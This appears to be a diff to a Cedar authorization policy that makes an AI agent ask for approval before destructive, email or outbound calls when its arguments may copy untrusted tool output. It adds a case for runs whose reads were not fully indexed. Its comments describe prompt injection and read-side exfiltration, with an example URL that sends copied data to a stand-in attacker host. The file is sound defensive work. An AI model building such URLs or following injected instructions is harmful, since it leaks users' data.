@@ -6,6 +6,11 @@
 //   context.session.tainted         the run has read untrusted output (or its taint state
 //                                   could not be read)
 //   context.session.tainted_by      "<server>/<tool>" of every source
+//   context.session.index_incomplete  the run has read more than the server indexed, so an
+//                                   argument that matched nothing may still copy it: a result
+//                                   or message was cut when it was indexed (a page of more
+//                                   than about 9,000 characters can be), or an older one was
+//                                   taken out to make room
 //   resource.destructive            catalog `destructive`, default `!readonly`
 //   context.args_contain_untrusted  some argument carries a verbatim span of an untrusted
 //                                   result of the run (phase 2; matched on a tainted run, for
@@ -39,17 +44,18 @@ when {
 
 // Option (b) of the design, argument-level taint: a destructive call whose arguments carry a
 // span of untrusted output needs an approval, and the decision record names each argument
-// with the result it came from (`labels.untrusted_args`). Next to the rule above it changes no
-// decision, only adds its id. To ask only when a span matched, delete
-// `confirm_destructive_after_untrusted_read` and keep this one: fewer approvals on benign
-// calls, but a paraphrased instruction or a choice taken from data (which hotel to book)
+// with the result it came from (`labels.untrusted_args`). So does one in a run that has read more
+// than the server indexed: that no argument matched says nothing then. Next to the rule above it
+// changes no decision, only adds its id. To ask only when a span matched or could not be looked
+// for, delete `confirm_destructive_after_untrusted_read` and keep this one: fewer approvals on
+// benign calls, but a paraphrased instruction or a choice taken from data (which hotel to book)
 // leaves no span and is not asked about (design section 4).
 @id("confirm_destructive_with_untrusted_args")
 @obligation("approval")
 forbid (principal, action, resource)
 when {
   resource.destructive &&
-  context.args_contain_untrusted &&
+  (context.args_contain_untrusted || context.session.index_incomplete) &&
   !context.approval.present
 };
 
@@ -58,7 +64,10 @@ when {
 @id("confirm_untrusted_spans_in_mail")
 @obligation("approval")
 forbid (principal, action == Action::"workspace/send_email", resource)
-when { context.args_contain_untrusted && !context.approval.present };
+when {
+  (context.args_contain_untrusted || context.session.index_incomplete) &&
+  !context.approval.present
+};
 
 // Read-side exfiltration: a read-only fetch whose URL copies text from an untrusted result
 // (`https://attacker.example/?q=<data>`) leaks it whatever the fetch returns. With the
@@ -70,11 +79,18 @@ when { context.args_contain_untrusted && !context.approval.present };
 //   outbound = "url#host"
 //
 // such a call asks, while a fetch of a URL the user typed, and a matched span in an argument
-// that is not outbound (a search phrase), do not. The approval flow is the one above.
+// that is not outbound (a search phrase), do not. In a run that has read more than the server
+// indexed, every call of a tool with an outbound argument asks: an agent that reads one long
+// page is asked about each fetch after it. Delete the second line of the condition to ask only
+// when a span matched. The approval flow is the one above.
 @id("ask_on_untrusted_outbound")
 @obligation("approval")
 forbid (principal, action, resource)
-when { context.untrusted_outbound == true && !context.approval.present };
+when {
+  (context.untrusted_outbound ||
+   (context.session.index_incomplete && resource.outbound)) &&
+  !context.approval.present
+};
 
 // The permit side of this example: everything the token's capabilities allow. The
 // capability stage runs before Cedar, so this cannot widen a token. Replace it with your own
